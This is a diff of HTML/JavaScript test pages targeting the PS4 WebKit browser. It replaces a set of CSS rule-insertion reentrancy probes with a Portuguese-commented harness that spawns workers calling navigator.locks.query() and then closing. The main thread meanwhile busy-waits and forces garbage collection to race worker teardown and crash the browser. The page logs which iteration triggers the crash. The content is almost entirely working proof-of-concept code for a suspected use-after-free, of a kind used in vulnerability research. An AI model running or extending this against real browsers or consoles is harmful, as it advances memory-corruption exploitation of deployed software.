@@ -1,332 +1,190 @@
-
 <!DOCTYPE html>
-<html>
+<html lang="pt-BR">
 <head>
 <meta charset="utf-8">
-<title>PS4 WebKit - RuleSetBuilder Reentrancy Battery</title>
-
-<style id="warmup-style">
-@font-face {
-    font-family: "WarmCache";
-    src: url("resources/Lato-Medium.ttf") format("truetype");
-    font-weight: normal;
-    font-style: normal;
-}
-</style>
-
+<title>WebLocks query() - race cross-thread (PS4)</title>
 <style>
-body {
-    background: white;
-    color: black;
-    font-family: sans-serif;
-}
-button {
-    display: block;
-    margin: 7px 0;
-    padding: 8px;
-}
-.target {
-    margin: 8px;
-    font-size: 24px;
-}
+  body { font-family: monospace; font-size: 14px; margin: 8px; }
+  #status { white-space: pre-wrap; }
+  label { display: block; margin: 4px 0; }
+  input { width: 120px; }
 </style>
 </head>
-
 <body>
-<h3>RuleSetBuilder Reentrancy Battery</h3>
+<p id="status">Carregando...</p>
 
-<button onclick="test1()">1 - Local font synchronous callback</button>
-<button onclick="test2()">2 - Cached URL font callback</button>
-<button onclick="test3()">3 - Replace existing @font-face</button>
-<button onclick="test4()">4 - Multiple @font-face rules in one build</button>
-<button onclick="test5()">5 - @keyframes resolver mutation</button>
-<button onclick="test6()">6 - @property registration</button>
-
-<div id="targets"></div>
-<pre id="log"></pre>
+<label>Queries por worker (N): <input id="inN" type="number" value="1000"></label>
+<label>Iterações: <input id="inIter" type="number" value="300"></label>
+<label>Busy-wait em ms (lista separada por vírgula; cicla por iteração):
+  <input id="inD" type="text" value="2,5,10,20,40" style="width:260px"></label>
 
 <script>
-(function () {
-    var output = document.getElementById("log");
-    var sequence = 0;
+// ---------------------------------------------------------------------
+// gc(): função fornecida pelo pesquisador (gcRec), sem alterações.
+// ---------------------------------------------------------------------
+function gc() {
+    function gcRec(n) {
+        if (n < 1)
+            return {};
+        var temp = { i: "ab" + i + (i / 100000) };
+        temp += "foo";
+        gcRec(n - 1);
+    }
+    for (var i = 0; i < 10000; i++)
+        gcRec(10);
+}
 
-    function log(message) {
-        output.textContent += message + "\n";
+// ---------------------------------------------------------------------
+// Utilitários
+// ---------------------------------------------------------------------
+var statusEl = document.getElementById('status');
+var inN = document.getElementById('inN');
+var inIter = document.getElementById('inIter');
+var inD = document.getElementById('inD');
+
+function setStatus(msg) {
+    statusEl.textContent = msg;
+}
+
+// Busy-wait na thread principal: enquanto isso a thread principal não
+// consome a fila de lambdas callOnMainThread, e o worker tem CPU para
+// destruir o WorkerGlobalScope / JSC::VM.
+function busyWait(ms) {
+    var end = Date.now() + ms;
+    while (Date.now() < end) { }
+}
+
+function parseDelays(text) {
+    var out = [];
+    var parts = text.split(',');
+    for (var k = 0; k < parts.length; k++) {
+        var v = parseInt(parts[k], 10);
+        if (!isNaN(v) && v >= 0)
+            out.push(v);
+    }
+    if (out.length === 0)
+        out.push(10);
+    return out;
+}
+
+// ---------------------------------------------------------------------
+// Verificação inicial
+// ---------------------------------------------------------------------
+if (typeof navigator.locks === 'undefined' || typeof navigator.locks.query !== 'function') {
+    setStatus('navigator.locks.query() NÃO disponível neste navegador. Teste abortado.');
+    throw new Error('WebLocks ausente');
+}
+
+// ---------------------------------------------------------------------
+// Worker: 'ready' primeiro, depois N queries, depois close().
+// close() faz o worker entrar no teardown logo após postar as queries.
+// Sem close() o worker NÃO encerra (o run loop só sai quando a fila é
+// terminada), então o script não pode simplesmente acabar.
+// ---------------------------------------------------------------------
+function buildWorkerSource(n) {
+    return [
+        "self.postMessage('ready');",
+        "for (var i = 0; i < " + n + "; i++) {",
+        "    self.navigator.locks.query();",
+        "}",
+        "self.close();"
+    ].join('\n');
+}
+
+function makeWorker(n) {
+    var src = buildWorkerSource(n);
+    var blob = new Blob([src], { type: 'application/javascript' });
+    var url = URL.createObjectURL(blob);
+    // Não revogar aqui: o fetch do script do worker é assíncrono.
+    return new Worker(url);
+}
+
+// ---------------------------------------------------------------------
+// Loop principal
+// ---------------------------------------------------------------------
+var iteration = 0;
+var delays = [];
+var running = false;
+var READY_TIMEOUT_MS = 5000;
+
+function spawn() {
+    var maxIter = Math.max(1, parseInt(inIter.value, 10) || 300);
+    if (iteration >= maxIter) {
+        setStatus('Concluído sem crash. Iterações: ' + iteration);
+        running = false;
+        return;
     }
 
-    function newTarget(name) {
-        var element = document.createElement("div");
-        element.className = "target";
-        element.textContent = name;
-        document.getElementById("targets").appendChild(element);
-        return element;
+    if (delays.length === 0)
+        delays = parseDelays(inD.value);
+
+    var n = Math.max(1, parseInt(inN.value, 10) || 1000);
+    var d = delays[iteration % delays.length];
+    iteration++;
+    running = true;
+
+    // Registrar antes de cada iteração: se a página cair, o último texto
+    // visível indica qual iteração (e qual D) causou o crash.
+    setStatus(
+        'iter ' + iteration + '/' + maxIter +
+        '  N=' + n + '  busy=' + d + 'ms\n' +
+        'aguardando ready...'
+    );
+
+    var w;
+    try {
+        w = makeWorker(n);
+    } catch (e) {
+        setStatus('Falha ao criar worker (iter ' + iteration + '): ' + e);
+        running = false;
+        return;
     }
 
-    function newSheet(name) {
-        var style = document.createElement("style");
-        style.type = "text/css";
-        style.setAttribute("data-test", name);
-        document.head.appendChild(style);
-        return style.sheet;
-    }
-
-    function flush(element) {
-        var computed = getComputedStyle(element);
-        var family = computed.fontFamily;
-        var width = element.offsetWidth;
-        var height = element.offsetHeight;
-
-        log("Computed family: " + family);
-        log("Layout: " + width + " x " + height);
-
-        return width + height;
-    }
-
-    function start(name) {
-        sequence++;
-        log("");
-        log("================================");
-        log("TEST " + sequence + ": " + name);
-        log("Font status before: " + document.fonts.status);
-    }
-
-    function finish(element) {
-        flush(element);
-        log("Font status after: " + document.fonts.status);
-        log("TEST END");
-    }
-
-    window.test1 = function () {
-        start("Local font synchronous callback");
-
-        try {
-            var sheet = newSheet("local-sync");
-            var target = newTarget("Local Helvetica callback");
-
-            sheet.insertRule(
-                '@font-face {' +
-                'font-family: "LocalSync";' +
-                'src: local("Helvetica");' +
-                'font-weight: normal;' +
-                '}',
-                0
-            );
-
-            sheet.insertRule(
-                '.target:last-child {' +
-                'font-family: "LocalSync";' +
-                'font-size: 32px;' +
-                '}',
-                1
-            );
-
-            log("@font-face inserted");
-            finish(target);
-        } catch (e) {
-            log("ERROR: " + e);
+    var gotReady = false;
+    var timer = setTimeout(function () {
+        if (!gotReady) {
+            // Worker não respondeu. Seguir em frente sem travar o loop.
+            try { w.terminate(); } catch (e) { }
+            setTimeout(spawn, 0);
         }
+    }, READY_TIMEOUT_MS);
+
+    w.onerror = function (e) {
+        clearTimeout(timer);
+        setStatus('Erro no worker (iter ' + iteration + '): ' + (e && e.message ? e.message : e));
+        setTimeout(spawn, 0);
     };
 
-    window.test2 = async function () {
-        start("Cached URL font callback");
+    w.onmessage = function (e) {
+        if (e.data !== 'ready')
+            return;
+        gotReady = true;
+        clearTimeout(timer);
 
-        try {
-            log("Warming URL font cache");
+        // Thread principal: esperar o worker destruir o escopo/VM.
+        busyWait(d);
 
-            var warm = await document.fonts.load(
-                "16px WarmCache",
-                "Warmup text"
-            );
+        // Mesma função gc() enviada pelo pesquisador.
+        gc();
 
-            log("Warmup completed: " + warm.length);
-
-            var sheet = newSheet("cached-url");
-            var target = newTarget("Cached URL callback");
-
-            sheet.insertRule(
-                '@font-face {' +
-                'font-family: "CachedURL";' +
-                'src: url("resources/Lato-Medium.ttf") format("truetype");' +
-                'font-weight: normal;' +
-                '}',
-                0
-            );
-
-            sheet.insertRule(
-                '.target:last-child {' +
-                'font-family: "CachedURL";' +
-                'font-size: 32px;' +
-                '}',
-                1
-            );
-
-            log("Cached @font-face inserted");
-            finish(target);
-        } catch (e) {
-            log("ERROR: " + e);
-        }
+        w = null;
+        setTimeout(spawn, 0);
     };
+}
 
-    window.test3 = function () {
-        start("Replace existing @font-face");
-
-        try {
-            var sheet = newSheet("replace-face");
-            var target = newTarget("Replace face target");
-
-            sheet.insertRule(
-                '@font-face {' +
-                'font-family: "ReplaceFace";' +
-                'src: local("Helvetica");' +
-                'font-weight: normal;' +
-                '}',
-                0
-            );
-
-            sheet.insertRule(
-                '.target:last-child {' +
-                'font-family: "ReplaceFace";' +
-                '}',
-                1
-            );
-
-            log("Initial face inserted");
-            flush(target);
-
-            log("Deleting original @font-face");
-            sheet.deleteRule(0);
-
-            log("Inserting replacement @font-face");
-
-            sheet.insertRule(
-                '@font-face {' +
-                'font-family: "ReplaceFace";' +
-                'src: local("Arial");' +
-                'font-weight: normal;' +
-                '}',
-                0
-            );
-
-            log("Replacement inserted");
-            finish(target);
-        } catch (e) {
-            log("ERROR: " + e);
-        }
+window.onload = function () {
+    setStatus('Pronto. Ajuste N/iterações/busy e clique em Iniciar.');
+    var btn = document.createElement('button');
+    btn.textContent = 'Iniciar';
+    btn.onclick = function () {
+        if (running)
+            return;
+        iteration = 0;
+        delays = [];
+        spawn();
     };
-
-    window.test4 = function () {
-        start("Multiple @font-face rules in one build");
-
-        try {
-            var sheet = newSheet("multiple-faces");
-            var target = newTarget("Multiple face target");
-
-            var rules = [
-                '@font-face {' +
-                'font-family: "BatchA";' +
-                'src: local("Helvetica");' +
-                '}',
-
-                '@font-face {' +
-                'font-family: "BatchB";' +
-                'src: local("Arial");' +
-                '}',
-
-                '@font-face {' +
-                'font-family: "BatchC";' +
-                'src: url("resources/Lato-Medium.ttf") format("truetype");' +
-                '}'
-            ];
-
-            for (var i = 0; i < rules.length; i++) {
-                sheet.insertRule(rules[i], sheet.cssRules.length);
-                log("Inserted face " + (i + 1));
-            }
-
-            sheet.insertRule(
-                '.target:last-child {' +
-                'font-family: "BatchA", "BatchB", "BatchC";' +
-                'font-size: 32px;' +
-                '}',
-                sheet.cssRules.length
-            );
-
-            finish(target);
-        } catch (e) {
-            log("ERROR: " + e);
-        }
-    };
-
-    window.test5 = function () {
-        start("@keyframes resolver mutation");
-
-        try {
-            var sheet = newSheet("keyframes");
-            var target = newTarget("Keyframes target");
-
-            sheet.insertRule(
-                '@keyframes ReentryAnimation {' +
-                '0% { opacity: 0.2; transform: translateX(0px); }' +
-                '50% { opacity: 1; transform: translateX(30px); }' +
-                '100% { opacity: 0.2; transform: translateX(0px); }' +
-                '}',
-                0
-            );
-
-            sheet.insertRule(
-                '.target:last-child {' +
-                'animation: ReentryAnimation 1s infinite;' +
-                '}',
-                1
-            );
-
-            log("@keyframes inserted");
-            finish(target);
-
-            var animation = target.getAnimations();
-            log("Animations returned: " + animation.length);
-        } catch (e) {
-            log("ERROR: " + e);
-        }
-    };
-
-    window.test6 = function () {
-        start("@property registration");
-
-        try {
-            var sheet = newSheet("property");
-            var target = newTarget("Registered property target");
-
-            sheet.insertRule(
-                '@property --reentry-length {' +
-                'syntax: "<length>";' +
-                'inherits: false;' +
-                'initial-value: 2px;' +
-                '}',
-                0
-            );
-
-            log("@property inserted");
-
-            sheet.insertRule(
-                '.target:last-child {' +
-                '--reentry-length: 18px;' +
-                'padding-left: var(--reentry-length);' +
-                '}',
-                1
-            );
-
-            log("Custom property rule inserted");
-            finish(target);
-        } catch (e) {
-            log("ERROR: " + e);
-        }
-    };
-
-    log("Battery ready");
-    log("PS4 RuleSetBuilder source-targeted tests");
-    log("Run one button at a time.");
-})();
+    document.body.appendChild(btn);
+};
 </script>
 </body>
 </html>
